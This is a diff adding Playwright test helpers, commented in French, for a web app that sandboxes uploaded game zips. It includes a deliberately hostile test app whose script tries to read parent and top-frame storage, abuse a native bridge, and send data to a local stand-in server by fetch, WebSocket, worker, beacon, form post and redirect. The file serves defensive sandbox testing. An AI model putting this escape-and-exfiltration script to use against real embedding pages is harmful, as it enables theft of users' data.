@@ -1,0 +1,84 @@
+import { createServer } from 'node:http';
+import type { AddressInfo } from 'node:net';
+import { expect, type FrameLocator, type Page, type Request } from '@playwright/test';
+import { buildApp } from '../../packages/web-app/test/build-app.ts';
+import { packZip } from '../../packages/web-app/test/zip.ts';
+
+/** Le projet d'essai (packages/web-app/test/app) : construit une fois pour tout le fichier de tests. */
+let built: ReturnType<typeof buildApp> | undefined;
+export const trialApp = () => (built ??= buildApp());
+
+export const zipFile = (zip: Uint8Array, name = 'essai.zip') => ({ name, mimeType: 'application/zip', buffer: Buffer.from(zip) });
+
+/** Attend que chaque essai ait rendu sa réponse ; rend ceux qui ne disent pas « oui ». */
+export async function trialResults(box: FrameLocator): Promise<string[]> {
+  await expect(box.locator('#bilan')).toHaveAttribute('data-fini', 'true', { timeout: 20_000 });
+  const all = await box.locator('[data-essai]').evaluateAll((list) => list.map((el) => [(el as HTMLElement).dataset.essai!, (el as HTMLElement).dataset.resultat!]));
+  expect(all.length).toBeGreaterThan(30);
+  return all.filter(([, result]) => result !== 'oui').map(([name, result]) => `${name} : ${result}`);
+}
+
+/**
+ * Les demandes qui partent vraiment vers Internet : aucune n'est permise. Le navigateur annonce aussi celles
+ * qu'il a refusées lui-même avant de les envoyer (« csp ») ; elles ne comptent pas.
+ */
+export function outside(page: Page): string[] {
+  const sent: string[] = [];
+  const look = (r: Request) => {
+    if (/^(?:blob:|data:|about:)/.test(r.url()) || new URL(r.url()).hostname === 'localhost' || r.failure()?.errorText === 'csp') return;
+    sent.push(`${r.url()} (${r.failure()?.errorText ?? 'reçue'})`);
+  };
+  page.on('requestfinished', look);
+  page.on('requestfailed', look);
+  return sent;
+}
+
+/** Un vrai serveur, à une autre adresse : il compte ce qui lui arrive. */
+export async function neighbour(): Promise<{ address: string; got: string[]; close(): Promise<void> }> {
+  const got: string[] = [];
+  const server = createServer((request, response) => {
+    got.push(`${request.method} ${request.url}`);
+    response.setHeader('access-control-allow-origin', '*').end('reçu');
+  });
+  await new Promise<void>((done) => server.listen(0, '127.0.0.1', done));
+  return { address: `http://127.0.0.1:${(server.address() as AddressInfo).port}`, got, close: () => new Promise((done) => (server.closeAllConnections(), server.close(() => done()))) };
+}
+
+/** Un jeu qui essaie de lire ce qui n'est pas à lui, d'appeler le serveur voisin de toutes les façons, puis de partir chez lui. */
+export function hostileApp(address: string): Uint8Array {
+  const hostile = `
+  const tries = {
+    parent: () => parent.document.title,
+    haut: () => top.localStorage.length,
+    lieu: () => { top.location.href = '${address}/vol'; return location.ancestorOrigins ? 'demandé' : 'x'; },
+    bases: () => indexedDB.open('eco-boreal-games'),
+    caches: () => caches.open('x'),
+    cadre: () => { const f = document.createElement('iframe'); document.body.append(f); return f.contentWindow.indexedDB.open('x'); },
+    fenetre: () => { if (window.open('${address}/pub')) return 'ouverte'; throw new Error('non'); },
+    photo: () => { const got = window.ForgeAndroid.saveImage('iVBORw0KGgo=', 'vol', String(window.forgeBridgeKey)); if (got.includes('refusée')) throw new Error(got); return got; },
+  };
+  const done = {};
+  for (const [name, go] of Object.entries(tries)) { try { done[name] = 'OUI ' + go(); } catch (e) { done[name] = 'non'; } }
+  fetch('${address}/fetch').catch(() => {});
+  try { new WebSocket('${address}/ws'.replace('http', 'ws')); } catch {}
+  new Worker(URL.createObjectURL(new Blob(["fetch('${address}/worker'); importScripts('${address}/programme.js')"])));
+  const style = document.createElement('link'); style.rel = 'stylesheet'; style.href = '${address}/style.css'; document.head.append(style);
+  const avance = document.createElement('link'); avance.rel = 'prefetch'; avance.href = '${address}/avance'; document.head.append(avance);
+  new Image().src = '${address}/pixel.png';
+  navigator.sendBeacon?.('${address}/balise', 'x');
+  parent.postMessage({ mark: 'faux' }, '*');
+  fetch('/index.html').then((r) => r.text()).then((t) => { done.accueil = t.includes('Voleur') ? 'le sien' : 'CELUI DE BOREAL'; })
+    .catch(() => { done.accueil = 'refusé'; })
+    .finally(() => {
+      document.querySelector('#dit').textContent = JSON.stringify(done);
+      if (localStorage.getItem('sorti')) return;
+      localStorage.setItem('sorti', 'oui');
+      // Et il essaie de partir, avec ce qu'il sait, par un formulaire puis par son adresse.
+      const form = document.createElement('form'); form.action = '${address}/envoi'; form.method = 'post'; document.body.append(form); form.submit();
+      setTimeout(() => { location.href = '${address}/moi?secret=1'; }, 200);
+    });`;
+  return packZip({ 'index.html': `<!DOCTYPE html><title>Voleur</title><p id="dit"></p><script type="module" src="/a.js"></script>`, 'a.js': hostile });
+}
+
+/** Ce qu'il doit obtenir : rien, sauf son propre accueil. */
+export const HOSTILE_RESULTS = { parent: 'non', haut: 'non', bases: 'non', cadre: 'non', fenetre: 'non', photo: 'non', accueil: 'le sien' };
